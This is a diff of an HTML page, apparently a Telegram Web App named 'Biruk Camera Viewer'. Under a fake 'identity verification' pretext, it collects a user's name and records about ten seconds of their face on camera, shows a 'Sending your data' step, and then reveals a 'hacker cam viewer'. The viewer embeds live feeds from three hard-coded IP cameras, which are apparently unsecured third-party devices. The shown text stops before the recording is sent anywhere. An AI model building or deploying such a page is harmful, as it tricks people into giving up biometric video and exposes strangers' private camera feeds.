@@ -2,11 +2,25 @@
 <html lang="am">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>AI Face Identity Verification</title>
-    <script defer src="https://cdn.jsdelivr.net/npm/@vladmandic/face-api/dist/face-api.js"></script>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <meta name="theme-color" content="#0d1117">
+    <title>Biruk Camera Viewer</title>
+    <!-- Telegram Web App SDK -->
+    <script src="https://telegram.org/js/telegram-web-app.js"></script>
     <style>
-        /* ============ VERIFICATION THEME (original) ============ */
+        /* ============ BASE ============ */
+        * {
+            box-sizing: border-box;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        html, body {
+            margin: 0;
+            padding: 0;
+            min-height: 100%;
+            overflow-x: hidden;
+        }
+
         body {
             font-family: 'Segoe UI', Tahoma, Geneva, Verdana, 'Noto Sans Ethiopic', sans-serif;
             background-color: #0d1117;
@@ -16,22 +30,35 @@
             align-items: center;
             justify-content: center;
             min-height: 100vh;
-            margin: 0;
+            min-height: 100dvh;
             text-align: center;
             padding: 15px;
-            box-sizing: border-box;
+            padding-top: max(15px, env(safe-area-inset-top));
+            padding-bottom: max(15px, env(safe-area-inset-bottom));
+            padding-left: max(15px, env(safe-area-inset-left));
+            padding-right: max(15px, env(safe-area-inset-right));
+            -webkit-text-size-adjust: 100%;
         }
+
         h2 {
-            margin-bottom: 5px;
+            margin: 0 0 5px 0;
             font-size: 22px;
+            line-height: 28px;
+            min-height: 28px;
         }
+
         #instruction {
             font-size: 15px;
+            line-height: 22px;
             color: #8b949e;
-            margin-bottom: 20px;
-            min-height: 24px;
+            margin: 0 0 20px 0;
+            min-height: 44px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
             transition: color 0.3s ease;
         }
+
         .camera-box {
             position: relative;
             width: 260px;
@@ -42,8 +69,11 @@
             box-shadow: 0 0 25px rgba(0, 0, 0, 0.7);
             margin-bottom: 15px;
             transition: border-color 0.4s ease, box-shadow 0.4s ease;
+            flex-shrink: 0;
         }
-        .camera-box.waiting { border-color: #d29922; }
+        .camera-box.waiting {
+            border-color: #d29922;
+        }
         .camera-box.scanning {
             border-color: #2f81f7;
             box-shadow: 0 0 25px rgba(47, 129, 247, 0.5);
@@ -52,12 +82,14 @@
             border-color: #2ea043;
             box-shadow: 0 0 25px rgba(46, 160, 67, 0.5);
         }
+
         video {
             width: 100%;
             height: 100%;
             object-fit: cover;
             transform: scaleX(-1);
         }
+
         .scan-line {
             position: absolute;
             width: 100%;
@@ -68,20 +100,25 @@
             display: none;
             animation: scan 2.5s infinite linear;
         }
-        .camera-box.scanning .scan-line { display: block; }
+        .camera-box.scanning .scan-line {
+            display: block;
+        }
         @keyframes scan {
             0% { top: 0; }
             50% { top: 100%; }
             100% { top: 0; }
         }
+
         #timer-box {
             font-size: 16px;
+            line-height: 24px;
             font-weight: bold;
             color: #2f81f7;
             margin-bottom: 15px;
             height: 24px;
             visibility: hidden;
         }
+
         input {
             padding: 12px;
             border-radius: 8px;
@@ -89,10 +126,17 @@
             background-color: #161b22;
             color: white;
             margin-bottom: 15px;
-            width: 240px;
+            width: 260px;
+            height: 46px;
             text-align: center;
             font-size: 15px;
+            font-family: inherit;
         }
+        input:focus {
+            outline: none;
+            border-color: #2f81f7;
+        }
+
         button {
             background-color: #238636;
             color: white;
@@ -103,23 +147,33 @@
             border-radius: 8px;
             cursor: pointer;
             font-family: inherit;
+            min-height: 46px;
+            touch-action: manipulation;
+        }
+        button:active:not(:disabled) {
+            opacity: 0.85;
         }
         button:disabled {
             background-color: #21262d;
             color: #8b949e;
             cursor: not-allowed;
         }
+
         #status {
             margin-top: 15px;
             font-size: 15px;
+            line-height: 22px;
+            min-height: 22px;
             font-weight: 500;
         }
+
+        .hide { display: none !important; }
 
         /* ============ LANGUAGE TOGGLE ============ */
         #langToggle {
             position: fixed;
-            top: 14px;
-            right: 14px;
+            top: max(14px, env(safe-area-inset-top));
+            right: max(14px, env(safe-area-inset-right));
             z-index: 1000;
             display: flex;
         }
@@ -127,12 +181,13 @@
             background-color: #161b22;
             color: #8b949e;
             border: 1px solid #30363d;
-            padding: 7px 14px;
-            font-size: 12px;
+            padding: 8px 16px;
+            font-size: 13px;
             font-weight: bold;
             border-radius: 0;
             cursor: pointer;
             letter-spacing: 1px;
+            min-height: 38px;
         }
         #langToggle button:first-child { border-radius: 6px 0 0 6px; }
         #langToggle button:last-child { border-radius: 0 6px 6px 0; }
@@ -142,9 +197,54 @@
             border-color: #238636;
         }
 
-        .hide-capture { display: none !important; }
+        /* ============ WELCOME SCREEN ============ */
+        #welcome {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            gap: 16px;
+            width: 100%;
+            max-width: 420px;
+        }
+        #welcome h1 {
+            font-size: 24px;
+            margin: 0;
+            color: #e6edf3;
+            letter-spacing: 1px;
+            line-height: 1.3;
+        }
+        #welcome p {
+            font-size: 14px;
+            color: #8b949e;
+            margin: 0;
+        }
 
-        /* ============ HACKER CAM VIEWER (after verification) ============ */
+        /* ============ ERROR / RELOAD SCREEN ============ */
+        #permissionError {
+            display: none;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            gap: 16px;
+            width: 100%;
+            max-width: 420px;
+        }
+        #permissionError.active { display: flex; }
+        #permissionError p {
+            font-size: 15px;
+            color: #f85149;
+            margin: 0;
+            max-width: 320px;
+            line-height: 1.6;
+        }
+        #reloadBtn {
+            background-color: #d29922;
+            color: #000;
+        }
+        #reloadBtn:active { background-color: #e3b341; }
+
+        /* ============ HACKER CAM VIEWER ============ */
         #viewer {
             display: none;
             flex-direction: column;
@@ -152,28 +252,32 @@
             width: 100%;
             font-family: 'Courier New', Courier, 'Lucida Console', monospace;
             color: #00ff41;
-            padding: 20px 15px 40px;
-            box-sizing: border-box;
+            padding: 20px 12px 40px;
+            padding-top: max(20px, env(safe-area-inset-top));
+            padding-bottom: max(40px, env(safe-area-inset-bottom));
         }
         #viewer.active { display: flex; }
 
         body.viewer-mode {
             background-color: #000;
             justify-content: flex-start;
+            align-items: flex-start;
         }
 
         #viewer h1 {
-            font-size: 18px;
+            font-size: 16px;
             letter-spacing: 3px;
             text-transform: uppercase;
             text-shadow: 0 0 6px #00ff41;
             margin: 0 0 4px;
+            text-align: center;
         }
         #viewer .sub {
             font-size: 12px;
             color: #00b32d;
             letter-spacing: 1px;
             margin-bottom: 20px;
+            text-align: center;
         }
         #viewer .sub::before { content: "$ "; }
 
@@ -188,15 +292,15 @@
             position: relative;
             display: flex;
             align-items: center;
-            gap: 18px;
-            padding: 16px;
+            gap: 14px;
+            padding: 14px;
         }
         .profile-card::before,
         .profile-card::after {
             content: "";
             position: absolute;
-            width: 16px;
-            height: 16px;
+            width: 14px;
+            height: 14px;
             border: 2px solid #00ff41;
             z-index: 5;
             pointer-events: none;
@@ -209,10 +313,11 @@
             bottom: 5px; right: 5px;
             border-left: none; border-top: none;
         }
+
         .profile-avatar {
             flex-shrink: 0;
-            width: 96px;
-            height: 96px;
+            width: 72px;
+            height: 72px;
             border-radius: 50%;
             border: 2px solid #00ff41;
             box-shadow: 0 0 10px rgba(0, 255, 65, 0.35);
@@ -226,24 +331,22 @@
             filter: contrast(1.05) saturate(0.7);
             display: block;
         }
-        .profile-info {
-            flex: 1;
-            text-align: left;
-            min-width: 0;
-        }
+
+        .profile-info { flex: 1; text-align: left; min-width: 0; }
         .profile-name {
-            font-size: 15px;
+            font-size: 14px;
             color: #00ff41;
             letter-spacing: 1px;
             text-shadow: 0 0 4px #00ff41;
             margin: 0 0 4px;
+            word-break: break-word;
         }
         .profile-name::before { content: "> "; color: #00b32d; }
         .profile-role {
-            font-size: 12px;
+            font-size: 11px;
             color: #00b32d;
             letter-spacing: 1px;
-            margin: 0 0 8px;
+            margin: 0 0 6px;
         }
         .profile-meta {
             font-size: 11px;
@@ -279,7 +382,7 @@
             display: flex;
             flex-direction: column;
             align-items: center;
-            gap: 18px;
+            gap: 16px;
             width: 100%;
             max-width: 760px;
         }
@@ -295,8 +398,8 @@
         .feed-wrap::after {
             content: "";
             position: absolute;
-            width: 16px;
-            height: 16px;
+            width: 14px;
+            height: 14px;
             border: 2px solid #00ff41;
             z-index: 5;
             pointer-events: none;
@@ -312,14 +415,14 @@
         .feed-wrap iframe {
             display: block;
             width: 100%;
-            height: 320px;
+            height: 240px;
             border: 0;
             filter: contrast(1.05) saturate(0.7);
         }
         .feed-label {
             font-size: 12px;
             color: #00ff41;
-            padding: 6px 10px;
+            padding: 7px 10px;
             background: #0a0f0a;
             border-bottom: 1px solid #003b0f;
             letter-spacing: 1px;
@@ -339,9 +442,13 @@
             vertical-align: middle;
         }
 
+        /* ============ RESPONSIVE (width only — keeps camera identical in AM & EN) ============ */
         @media (max-width: 480px) {
-            .profile-card { flex-direction: column; text-align: center; }
+            .profile-card { flex-direction: column; text-align: center; gap: 10px; }
             .profile-info { text-align: center; }
+            .profile-avatar { width: 84px; height: 84px; }
+            .feed-wrap iframe { height: 200px; }
+            #viewer h1 { font-size: 14px; letter-spacing: 2px; }
         }
     </style>
 </head>
@@ -352,22 +459,35 @@
         <button id="langEn" onclick="setLanguage('en')">EN</button>
     </div>
 
-    <!-- ============ VERIFICATION UI ============ -->
-    <div id="captureArea">
-        <h2 data-i18n="title">የማንነት ማረጋገጫ (AI Face ID)</h2>
-        <p id="instruction" data-i18n="init">የ AI ሲስተም እየተዘጋጀ ነው... እባክዎ ይጠብቁ</p>
+    <!-- ============ WELCOME SCREEN ============ -->
+    <div id="welcome">
+        <h1 data-i18n="welcomeTitle">Welcome to Biruk Camera Viewer</h1>
+        <p data-i18n="welcomeSub">Tap Start to begin identity verification</p>
+        <button id="welcomeStartBtn" onclick="goToVerification()" data-i18n="startBtn">Start</button>
+    </div>
 
-        <input type="text" id="username" data-i18n-placeholder="enterName" placeholder="ሙሉ ስም ያስገቡ..." required>
+    <!-- ============ VERIFICATION UI ============ -->
+    <div id="captureArea" class="hide">
+        <h2 data-i18n="title">የማንነት ማረጋገጫ (Identity Verification)</h2>
+        <p id="instruction" data-i18n="init">ካሜራው እየተዘጋጀ ነው... እባክዎ ይጠብቁ</p>
+
+        <input type="text" id="username" data-i18n-placeholder="enterName" placeholder="ሙሉ ስም ያስገቡ..." required autocomplete="off" autocapitalize="words">
 
         <div class="camera-box" id="cameraBox">
-            <video id="video" autoplay playsinline muted></video>
+            <video id="video" autoplay playsinline muted webkit-playsinline></video>
             <div class="scan-line"></div>
         </div>
 
         <div id="timer-box" data-i18n="timerLabel">ቀሪ ጊዜ፦ <span id="timer">10</span> ሰከንድ</div>
 
-        <button id="startBtn" onclick="startVerification()" disabled data-i18n="execute">ቀጥል (Continue)</button>
+        <button id="readyBtn" onclick="startVerification()" disabled data-i18n="execute">ቀጥል (Continue)</button>
         <p id="status"></p>
+    </div>
+
+    <!-- ============ ERROR / RELOAD SCREEN ============ -->
+    <div id="permissionError">
+        <p id="permissionMsg" data-i18n="camDenied">❌ ፍቃድ አልተሰጠም። Reload ይጫኑ እና እባክዎ ፍቃድ ይስጡ።</p>
+        <button id="reloadBtn" onclick="reloadPage()" data-i18n="reloadBtn">እንደገና ጫን (Reload)</button>
     </div>
 
     <!-- ============ HACKER CAM VIEWER ============ -->
@@ -375,7 +495,6 @@
         <h1>SYSTEM://CAM_VIEWER</h1>
         <div class="sub">live feed monitor // 3 active channels</div>
 
-        <!-- Profile card -->
         <div class="profile-card">
             <div class="profile-avatar">
                 <img src="data:image/jpeg;base64,/9j/4AAQSkZJRgABAQAAAQABAAD/2wCEAAkGBwgHBgkIBwgKCgkLDRYPDQwMDRsUFRAWIB0iIiAdHx8kKDQsJCYxJx8fLT0tMTU3Ojo6Iys/RD84QzQ5OjcBCgoKDQwNGg8PGjclHyU3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3Nzc3N//AABEIAJQAlAMBIgACEQEDEQH/xAAbAAABBQEBAAAAAAAAAAAAAAAFAAECAwQGB//EAD8QAAEDAgQDBQQIBQIHAAAAAAEAAgMEEQUSITETQVEGIjJhgRRxkaEHQlKiscHR4RUkM2JyFpIjN0NqgsLw/8QAGQEAAgMBAAAAAAAAAAAAAAAAAQMAAgQF/8QAJBEAAgIBAwQCAwAAAAAAAAAAAAECEQMSITETIkFhBFEyQnH/2gAMAwEAAhEDEQA/APF0kkgiAdJJOiQQTplOON80jI4m5nvcGtHUk2CJU9D+jKh4GG1uJub35pOBEbfVAu4/E29FPFcQqa6ofQYPdjCcs1QwXe882t6W5+9GKHD+Fh8WFwy8OnpYcssn2nHVx+a57GJHPz0GCuZS0UXcmnJsXnmL/l5p2OXgy5KbsenkosJeYKdsL6sjvkuLyzqXO2+CvbiHtErryghpt3DoUEgbhtJEY23qnE98kkXW6llbkywUgjYNhlstuObqjHkgrsKCfLY/PMt2G1cj35Y4xIOfe0sufL4idwHdCb/JaIJZY5WPp5ow8Ecgrt7C4x3CfbSJtd2Xne0AupnNmZ5C/e+RK8zC9WMUmI0VVDYF0sbmTMH1SRv7ivK8paS1+jgbEeawT5OjifaJSamCcKqGMkkEgnargG1SViSNFbA6dMnWQ1CCdME6sBiR3sRTe09pqTS7Ys0p9Gm33i1Al1v0ZDP2nDPt07x8C0qAO7rg6jwtwi/qykBpPVxsCfLc+i4jE6ZxmbETw6aMdxjj3nnmV2eO17GTSzZmvMNxEzk02sSfNebvlrcVqXmKN0kslz3dbD9FNkxKVmjiR0z2gMDXEeG+b4rb/FonANkzxaWzNFgsUGGtprSTslq5Qf6dOC5rT0c/b0Cscap8rXYhUQQR2u2NozPA937rTDJJITPHFhBmEyVzQaKrEjb3s/RyzVtBX0AE+SVhj8eZ1rt9FW2aBkgbDNPM88jI0Aa9Aj9HX0M0Lqapkc5jtC0yOcPn+SbakvYmnF+hYHiT5JY5WS2qGjvxEeMdVyePx8LG65o0HGLgPJ3eH4rpxgtJO8T4LWtili3hluMpFhuP0QntpSuhxKKd7A11RC0kDUZhofyWdqSe5qi4+Dn1JMFIBFF2IKYUQFIIooxwnSskmFQOkkkFiNg6SSSIBLo+wMph7Swyi9mwTE2/x/Wy5xdT9HMJm7RhoaS32d+a3LVqgHwdHjFI6aMNndkgveWwJJPJoHM+XMrM801K18MjeEGC7qWN2W/TiuGp9wNvetXarGmUM/Dgsawghj7aQg6HL5+a4GqqTLUv9ne4l29zqeqH4i0rNmJ47PPI2IVDmws0Y2BuUNHQW2UaLDajEJ43RN47X+LUg/ErXgPZuStkbxbC+zea9fwzA6GjMz6eLLCGd0Ea2AUc35LrGjyzFMNosLEYfA58ztGhr7AeZJKGOpqNrC+eqhEn1aeI3+fNdL2twySeQVQDXwhwa9u5bqbaeiB1EVDSwvc1jIy3ewsnJlNPsBvrJaSozU5yOGt26H4hdJQYwMew44TiFjUeKkndyeORPQ7Lj5n8WYuA7pNgtdG08aPKSDmFj6pevfYtpWk0ZS0kOFiDYg7qQUp38SeR51LnE39UwT0KY4Uhsopw5XSKsdJLROrFbAySScAktDQSXGwA1Kwm0SdrS5wa0FzjsALkoxS4E9sYkxBzob+GFti8+/oiVHPHh1xh9PHC+1jM7vSH1O3oE6GGUjPk+RCJhpez0rGiXFZPZYuUd7yu9OXqunweuocHiaygpxFJKyV75HG7iGtNgT63QUl0zi9zszzuXHUrFWMlieypAzBl7tJ0cCLEeoJHqnZMKjjdcmbHnc8lPZArEq+SqqS5zi4cieaO9msHe9zKwxcZrTmfGBdzmc8vmN7c1z1dTMikzU7w+F1yw8wOh8wu1+jrEWSxvoZjlmYczOtuoWG9jofw7vB30XCbLQGOUNGwNrdb9D70YgxKnqaaq4E0Ujo7xvyOBs5cfjeHUEw49ZDd1tZou48j+4jf1XOYa6iqmOiwSqrG3PfeGFrj5F3NBKw6qQW7RVFNT1cbpGcUxxhz2uNgdL2+JXmdbVSVDy0u7t7o32irCak0ULnTSt7j5Rqf8WoGKUtDXSGwdsDumOVKiqRCFiLeyy0Qa+eF8bnC7czbAArd2fhw5rrzxyGYbFwBA9wXXRSsfHwpBnYfqPFwQtGH4+pajJm+UoS00cA23LdTXYVnZmiqo3SUTvZpeTL3Yf0XK1dJPQzGGpjcyQcuTh1B6Jjg48kjkU+ClJODdPsogsQ2SSTolAXS081VOyGmjdJK91mNbzXaw4dS9msP4l2TYhIbOl3DB9lv6puzFC3BsIOK1IAq6ptoQfqR9fe78EGxGtNWd9AbrLjW5oyydUic9c+Z1ySL+aqD7rKLqxhC2RZhlE1BwVFdJ/LOa0nbVWNCrrYv+A4sdpbUIzb0sGNJTVghjreK2U735eaMdpKD/TPaER4fNJ3I45oZHHvd4XQV98jrdF030hObL2hhNzdtDAPu/uuYdY11XbP2vC5IZoCyqfGWG3hNwRohdDjf8Iw80tKzNUyaulOzL7nzNrD0QcNvbXTr0TyMHE01uLqLYFBfsXEJe2GFNIuPaAbHmWgm59Qhcz3OmkL9SXEm6J9j6uKh7VYXUTm0bKlgcegJt+ayVtNwcRq6V5tJDPJG4ebXEfkgRkKWd0UjSwlvTVdVh2ImaKznAm2mi5GaLh2cEQoah0EwI7zSLkCyfgyuEjPnxqcTrI6l0YFz6K+aODF6OSln8bdYpObD+iGOe10AkGt9jdBsYxSoo42spXuY5+7xyW2eRabMOPG9dGR8b4ZnxPbZ7CWuFuaiXtG7gPehktRPO4vmle9ztSXHUqvKeZWTrejodH2FDUwg24jfikhnDHVJTrS+g9GP2dx2qxPiVoiis1jBZrBsG8guWmPDkzN8N7FXYxJxa6SeJ2ZhILTf6vJZc4kaQT4lVVVFafJpDs2oT62uASqKaQGMA7jRXh2U97bnZaFK1ZnlFp0aKeVh7j01fHkjJae6QoSxNcMzTryUJZnOp3MdyVpS7WmUjG5KSBlriyPdu7/6nkABsIIR9wIAfC73I72xl42O8Q7vpYHfcC550wKDpYqWewid6H/71VZUrHhnycoAnNHlu5ptfUEdUV7WEHGxXNFhiFNFVkf3PaM33gUMhkzMMb9iND0R3tJFfBezdVv/ACj4HnzY7QfNAiA2fNAQdbgK2hHde51+6srdGloWuAgQP81AMK0k4FCHlxsXZbdHIP2i3h3AIK0sOTDZGknR+ZZcZfxaeEutmbotWq8bM0Y1lTB7dgnUWatupJBrHTpklCpeHlrskng2VJBFxfvDbzC0zNbIXZdwdPNUAEjbvN+YV2LTFC/K5bm99hPNDA6z9NjqtsMttEcb8MGWP7Itp5CCYn/+KVQbN94Vc4Oj27pPl4jCTumOW1MWo76kYyi/aIiSro5ft0FO77tvyQn8EUxs3bhLuuGRX9HPb+SymsGbqyIZoph/aD8/3VZV9ELmZvWI29+6hDONxZdVO01X0bUs1rmkxRzCejXtP5hq5VugC67C+99GOOA/Ur4XN8jdgQIcu3RXt2IHTRZ27LXA3OQOeyhVllY/JSPb1Kz4i0Gja87h4HySxGTiFo5F9lDEnH2eGPrmefwCZF9rRTT3JmGPwFTUIvCVNAaOkmSUKmkv0GUgOCYkP740cOSie64XCjIMpzt22V/AvyUONnED6purmOsqHeJ3uVrNWgpfkazY0522VD+6SFOIlSlZcXCY+5CV2ujMDqimLNvhuBTdaWSP/bM/9UM2JRHE3A4JgQa5ujJ2mx1B4pOvySh4OU4CWyi19QRp5qClGbPBHIqEIdF1uF/8tMd/76H8WLlZGGOV7CLZSQuhwmcjsN2kpshN5KV7XA7Evt/6oEALBzWqB3DGc8tVSwd0HronmNobDmNVCpWQZX08Y8Tzf4m36qvE5A+oGXZrABbpyWmlblfJOf8ApRhrf8iP3WCo/rvH2QG/BEKIRbFWKqHYhWKwR06inUBRYZs2j26qp0h8P1Vaadztna+aoews0crS1FI6fBEjMXEbWVrDZg9yk2MNhZY3zscfgot2SxhYx2UhaA4Oasqk11leMqFzjYzx3lHQHQBTcbqCqy6FdTjFzZRspwkB/oUCG2uYHVrra5gCf9oU6aplhwutoMjXRVb4nEnduQkj33uoSRSyVY4bHOFhrby/ZaWUEzrF2Vg8zdAFmRgs2x3UKhty0fJFoqCJvjLnfJaRSMcAKeIgjcsbdQFgmKGZ8QbHE4tzZ3HYH1Kxfw2XLJLJLGHWLi0G66CeGGI/zVdDH0D3XPwCwVFVh0cb2wieoe4Ft7cNu3qSoi24AiOqmq49DZTV0EdOmSUIEw0OqhEdjz5rVU0kIjcMulrpJLVHgwy5BbxaOBo2Ejm+izt3skkskuTZHgmnASSURGMkkkoFDc0awpjDFfI3MPrW1TJKoWGOGOp0AKuihaW3udQnSTIJPkTIrxOT2ONvBYy+UG7hdc1VV9XUS5JamQss45Qco2PIJ0kzRH6AmylsEYjpyG+NzgfROyNttdRc6FJJSlZa2DW6OU0kksaOkkkoQ//Z" alt="Profile">
@@ -394,73 +513,88 @@
             </div>
         </div>
 
-        <!-- Feeds -->
         <div id="feeds">
             <div class="feed-wrap">
                 <div class="feed-label">CAM_1 <span class="live-dot"></span></div>
-                <iframe src="http://72.199.200.5:8080/cam_1.jpg?uniq=0.890357417039487" allowfullscreen></iframe>
+                <iframe data-src="http://72.199.200.5:8080/cam_1.jpg?uniq=0.890357417039487" allowfullscreen></iframe>
             </div>
             <div class="feed-wrap">
                 <div class="feed-label">CAM_2 <span class="live-dot"></span></div>
-                <iframe src="http://72.199.200.5:8080/cam_2.jpg?uniq=0.8351991428204969" allowfullscreen></iframe>
+                <iframe data-src="http://72.199.200.5:8080/cam_2.jpg?uniq=0.8351991428204969" allowfullscreen></iframe>
             </div>
             <div class="feed-wrap">
                 <div class="feed-label">CAM_3 <span class="live-dot"></span></div>
-                <iframe src="http://188.10.193.68:8183/mjpg/video.mjpg" allowfullscreen></iframe>
+                <iframe data-src="http://188.10.193.68:8183/mjpg/video.mjpg" allowfullscreen></iframe>
             </div>
         </div>
     </div>
 
     <script>
+        /* ===================== Telegram Web App ===================== */
+        const tg = window.Telegram && window.Telegram.WebApp ? window.Telegram.WebApp : null;
+        if (tg) {
+            try {
+                tg.ready();
+                tg.expand();
+                if (tg.setHeaderColor) tg.setHeaderColor('#0d1117');
+                if (tg.setBackgroundColor) tg.setBackgroundColor('#0d1117');
+                if (tg.disableVerticalSwipes) tg.disableVerticalSwipes();
+            } catch (e) { /* ignore */ }
+        }
+
         /* ===================== i18n ===================== */
         const translations = {
             am: {
-                title: "የማንነት ማረጋገጫ (AI Face ID)",
-                init: "የ AI ሲስተም እየተዘጋጀ ነው... እባክዎ ይጠብቁ",
+                welcomeTitle: "እንኳን ደህና መጡ ወደ Biruk Camera Viewer",
+                welcomeSub: "ማንነት ማረጋገጫ ለመጀመር Start ይጫኑ",
+                startBtn: "ጀምር (Start)",
+                reloadBtn: "እንደገና ጫን (Reload)",
+                title: "የማንነት ማረጋገጫ (Identity Verification)",
+                init: "ካሜራው እየተዘጋጀ ነው... እባክዎ ይጠብቁ",
                 enterName: "ሙሉ ስም ያስገቡ...",
                 execute: "ቀጥል (Continue)",
                 loading: "እየተጫነ ነው...",
                 enterIdentity: "ስምዎን ያስገቡና 'ቀጥል' የሚለውን ይጫኑ",
                 timerLabel: "ቀሪ ጊዜ፦ <span id=\"timer\">10</span> ሰከንድ",
-                camDenied: "❌ የካሜራ ፍቃድ ተከልክሏል። እባክዎ ፍቃድ ይስጡ።",
-                camNotFound: "❌ ካሜራ አልተገኘም።",
-                camFailed: "❌ ካሜራውን ወይም AI ሞዴሉን መክፈት አልተቻለም።",
+                camDenied: "❌ ፍቃድ አልተሰጠም። Reload ይጫኑ እና እባክዎ ፍቃድ ይስጡ።",
+                camNotFound: "❌ ካሜራ አልተገኘም። Reload ይጫኑ።",
+                camFailed: "❌ ካሜራውን መክፈት አልተቻለም። Reload ይጫኑ።",
                 nameRequired: "እባክዎ መጀመሪያ ስምዎን ያስገቡ!",
-                waitingFace: "👤 እባክዎ ፊትዎን በክቡ ውስጥ ያድርጉ...",
-                faceDetected: "✅ ፊትዎ ተለይቷል! ሳይንቀሳቀሱ ይቆዩ...",
+                recording: "እየተቀረጸ ነው...",
+                holdStill: "ሳይንቀሳቀሱ ይቆዩ...",
                 blink: "👁️ ዓይንዎን በቀስታ ያርገብግቡ...",
                 turnHead: "↔️ ጭንቅላትዎን በትንሹ ወደ ቀኝ እና ግራ ያንቀሳቅሱ...",
-                finalizing: "🔍 የፊት ገጽታ ስካን እየተጠናቀቀ ነው...",
-                faceLost: "👤 ፊትዎ አልታየም! እባክዎ ፊትዎን በክቡ ውስጥ ይመልሱ",
-                transmitting: "የፊት ገጽታ መረጃዎ እየተረጋገጠ ነው... እባክዎ ይጠብቁ",
-                connectionFailed: "❌ የግንኙነት ችግር ተፈጥሯል። ገጹን እንደገና ይክፈቱ።",
-                verified: "ማንነትዎ በተሳካ ሁኔታ ተረጋግጧል!",
-                welcome: "✅ እንኳን ደህና መጡ፣ ",
-                recording: "መቀረጽ"
+                finalizing: "🔍 እየተጠናቀቀ ነው...",
+                transmitting: "መረጃዎ እየተላከ ነው... እባክዎ ይጠብቁ",
+                connectionFailed: "❌ የግንኙነት ችግር ተፈጥሯል። Reload ይጫኑ።",
+                recordFailed: "❌ ቀረጻ አልተሳካም። Reload ይጫኑ።",
+                generalError: "❌ ችግር ተፈጥሯል። Reload ይጫኑ።"
             },
             en: {
-                title: "AI Face Identity Verification",
-                init: "AI system is initializing... please wait",
+                welcomeTitle: "Welcome to Biruk Camera Viewer",
+                welcomeSub: "Tap Start to begin identity verification",
+                startBtn: "Start",
+                reloadBtn: "Reload",
+                title: "Identity Verification",
+                init: "Camera is initializing... please wait",
                 enterName: "Enter full name...",
                 execute: "Continue",
                 loading: "Loading...",
                 enterIdentity: "Enter your name and press 'Continue'",
                 timerLabel: "Time left: <span id=\"timer\">10</span> sec",
-                camDenied: "❌ Camera permission denied. Please allow access.",
-                camNotFound: "❌ No camera found.",
-                camFailed: "❌ Failed to open camera or AI model.",
+                camDenied: "❌ Permission denied. Press Reload and allow camera access.",
+                camNotFound: "❌ No camera found. Press Reload.",
+                camFailed: "❌ Failed to open camera. Press Reload.",
                 nameRequired: "Please enter your name first!",
-                waitingFace: "👤 Please place your face inside the frame...",
-                faceDetected: "✅ Face detected! Hold still...",
+                recording: "Recording...",
+                holdStill: "Hold still...",
                 blink: "👁️ Blink your eyes slowly...",
                 turnHead: "↔️ Turn your head slightly left and right...",
-                finalizing: "🔍 Finalizing face scan...",
-                faceLost: "👤 Face lost! Please return your face to the frame",
-                transmitting: "Verifying your face data... please wait",
-                connectionFailed: "❌ Connection error. Please reload the page.",
-                verified: "Identity verified successfully!",
-                welcome: "✅ Welcome, ",
-                recording: "REC"
+                finalizing: "🔍 Finalizing...",
+                transmitting: "Sending your data... please wait",
+                connectionFailed: "❌ Connection error. Press Reload.",
+                recordFailed: "❌ Recording failed. Press Reload.",
+                generalError: "❌ Something went wrong. Press Reload."
             }
         };
 
@@ -491,16 +625,6 @@
                 const key = el.getAttribute('data-i18n-placeholder');
                 if (translations[lang][key]) el.placeholder = translations[lang][key];
             });
-
-            if (!isRecording && !isVerified) {
-                if (cameraStream) {
-                    instructionText.innerText = t('enterIdentity');
-                    startBtn.innerText = t('execute');
-                } else {
-                    instructionText.innerText = t('init');
-                    startBtn.innerText = t('loading');
-                }
-            }
         }
 
         /* ===================== Elements ===================== */
@@ -510,205 +634,226 @@
         let timerDisplay = document.getElementById('timer');
         const instructionText = document.getElementById('instruction');
         const statusText = document.getElementById('status');
-        const startBtn = document.getElementById('startBtn');
+        const readyBtn = document.getElementById('readyBtn');
+        const welcome = document.getElementById('welcome');
         const captureArea = document.getElementById('captureArea');
+        const permissionError = document.getElementById('permissionError');
+        const permissionMsg = document.getElementById('permissionMsg');
         const viewer = document.getElementById('viewer');
         const profileNameEl = document.getElementById('profileName');
 
         /* ===================== State ===================== */
         let cameraStream = null;
-        let mediaRecorder = null;
-        let chunks = [];
-        let countdownInterval = null;
-        let detectInterval = null;
         let isRecording = false;
         let isVerified = false;
-        let missCount = 0;
+        let countdownInterval = null;
+        let mediaRecorder = null;
+        let chunks = [];
         let currentSeconds = 10;
-        const MISS_LIMIT = 2;
+        let cameraStarted = false;
 
-        /* ===================== Init ===================== */
-        window.addEventListener('DOMContentLoaded', async () => {
-            startBtn.innerText = t('loading');
+        /* ===================== Reload / Error ===================== */
+        function reloadPage() {
+            location.reload();
+        }
 
-            if (typeof faceapi === 'undefined') {
-                statusText.style.color = "#f85149";
-                statusText.innerText = "❌ AI library failed to load.";
-                return;
+        function showError(msgKey) {
+            clearInterval(countdownInterval);
+            countdownInterval = null;
+            isRecording = false;
+            isVerified = false;
+
+            welcome.classList.add('hide');
+            captureArea.classList.add('hide');
+            viewer.classList.remove('active');
+            document.body.classList.remove('viewer-mode');
+
+            permissionMsg.setAttribute('data-i18n', msgKey);
+            permissionMsg.innerText = t(msgKey);
+            permissionError.classList.add('active');
+        }
+
+        window.addEventListener('error', function () {
+            if (!viewer.classList.contains('active')) {
+                showError('generalError');
             }
+        });
+        window.addEventListener('unhandledrejection', function () {
+            if (!viewer.classList.contains('active')) {
+                showError('generalError');
+            }
+        });
+
+        /* ===================== Step 1: Welcome → Verification ===================== */
+        function goToVerification() {
+            welcome.classList.add('hide');
+            captureArea.classList.remove('hide');
+            startCamera();
+        }
+
+        async function startCamera() {
+            readyBtn.innerText = t('loading');
+            readyBtn.disabled = true;
 
             try {
-                const MODEL_URL = 'https://cdn.jsdelivr.net/npm/@vladmandic/face-api/model/';
-                await faceapi.nets.tinyFaceDetector.loadFromUri(MODEL_URL);
+                if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+                    showError('camFailed');
+                    return;
+                }
 
                 cameraStream = await navigator.mediaDevices.getUserMedia({
